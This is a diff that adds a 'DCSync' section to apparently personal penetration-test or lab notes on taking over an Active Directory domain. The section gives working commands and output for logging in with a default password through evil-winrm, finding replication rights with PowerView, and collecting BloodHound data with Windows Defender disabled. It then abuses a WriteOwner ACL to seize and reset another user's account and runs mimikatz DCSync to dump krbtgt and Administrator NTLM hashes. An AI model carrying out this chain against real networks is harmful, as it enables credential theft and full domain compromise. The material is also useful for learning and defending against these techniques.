@@ -214,3 +214,143 @@ e0ab5f1ab113976aeb9445f8fb2fdbf255ae59fd8ef4333a269b4771acd3
 67a9799783e8a742fdb:mike
 ```
 > http_svc: mike
+
+## DCSync
+
+### Recon:
+> Using Powerview with our initial access, accounts with directory replication rights can be found, in order to DCsync. 
+> However to gain access to those accounts, some form of privilege escalation is needed, which BloodHound will help to find.
+
+> Account from intial access:
+```
+description: Company default password(Reset ASAP)
+sAMAccountName: nichole.janelle
+```
+```
+evil-winrm -i 10.10.10.100 -u nichole.janelle -p change132
+```
+
+
+### PowerSploit
+> Using powerview to see which accounts have "directory replication"
+```
+upload PowerView.ps1
+```
+```
+import-module .\PowerView.ps1
+Get-ObjectACL "DC=change,DC=me" -ResolveGUIDs | ? {($_.ObjectAceType -match 'Replication-Get')}
+```
+Output:
+```
+AceQualifier           : AccessAllowed                                                                  
+ObjectDN               : DC=change,DC=me                                                                
+ActiveDirectoryRights  : ExtendedRight                                                                  
+ObjectAceType          : DS-Replication-Get-Changes-In-Filtered-Set                                                                                                             
+SecurityIdentifier     : S-1-5-21-899434533-4132491356-2237190077-1657
+```
+> Converting the SID to domain name *(Does not work for builtin accounts)
+```
+Get-ADUser -Identity S-1-5-21-899434533-4132491356-2237190077-1657 
+```
+Output:
+> Filippa Claudina has directory replication rights.
+```
+DistinguishedName : CN=Filippa Claudina,CN=Users,DC=change,DC=me
+Name              : Filippa Claudina
+ObjectGUID        : 8aac2476-2c50-4e10-9487-2afae074f4c2
+SamAccountName    : filippa.claudina
+SID               : S-1-5-21-899434533-4132491356-2237190077-1657
+Surname           : Claudina
+UserPrincipalName : Filippa.Claudina@change.me
+```
+
+### BloodHound
+###### Installation
+```
+sudo apt intsall neo4j
+sudo neo4j console
+
+Login to http://localhost:7474 (neo4j:neo4j)
+*Prompt for password change*
+
+./BloodHound --no-sandbox
+Login with neo4j:password
+
+https://github.com/BloodHoundAD/BloodHound
+```
+> Run SharpHound.exe to collect information *(Disable Windows Defender)
+```
+upload SharpHound.exe
+```
+```
+.\SharpHound.exe
+```
+```
+download 0210912204149_BloodHound.zip
+```
+
+![](https://i.imgur.com/5DWHdt8.png)
+>nichole.janelle has "WriteOwner" over filippa.claudina (replication account). 
+> 
+>  *If none of the accounts are linked you may need to run the script until you get one.
+
+### ACL abuse
+>Change nichole.janelle's rights from "Own" to "GenericAll"
+```
+import .\PowerView.ps1
+
+$SecPassword = ConvertTo-SecureString 'change134' -AsPlainText -Force
+
+$Cred = New-Object 
+System.Management.Automation.PSCredential('change.me\nichole.janelle', $SecPassword)
+
+Set-DomainObjectOwner -Credential $Cred -Identity filippa.claudina -OwnerIdentity nichole.janelle
+
+Add-DomainObjectAcl -Credential $Cred -TargetIdentity filippa.claudina -PrincipalIdentity nichole.janelle -Rights All
+```
+> Log in to filippa.claudina
+```
+net user filippa.claudina 1234 /domain
+evil-winrm -i 10.10.10.100 -u filippa.claudina -p 1234
+```
+
+## DCsync via mimikatz
+```
+upload mimikatz.exe
+```
+```
+.\mimikatz.exe "lsadump::dcsync /user:krbtgt" exit
+```
+```
+* SAM ACCOUNT **                                                                           
+                                                                                            
+SAM Username         : krbtgt                                                               
+Account Type         : 30000000 ( USER_OBJECT )                                             
+User Account Control : 00000202 ( ACCOUNTDISABLE NORMAL_ACCOUNT )                           
+Account expiration   :                                                                      
+Password last change : 31/8/2021 6:36:24 PM                                                 
+Object Security ID   : S-1-5-21-899434533-4132491356-2237190077-502                         
+Object Relative ID   : 502                                                                  
+                                                                                            
+Credentials:                                                                                
+  Hash NTLM: 1904f1e6c79caf1a92aab3bc1215da5c                                               
+    ntlm- 0: 1904f1e6c79caf1a92aab3bc1215da5c                                               
+    lm  - 0: 5281a28c7aa26b3ef017a47789107617               
+```
+
+
+````
+** SAM ACCOUNT **
+
+SAM Username         : Administrator
+Account Type         : 30000000 ( USER_OBJECT )
+User Account Control : 00010200 ( NORMAL_ACCOUNT DONT_EXPIRE_PASSWD )
+Account expiration   :
+Password last change : 7/6/2021 10:14:55 PM
+Object Security ID   : S-1-5-21-899434533-4132491356-2237190077-500
+Object Relative ID   : 500
+
+Credentials:
+  Hash NTLM: 92937945b518814341de3f726500d4ff
+
+````
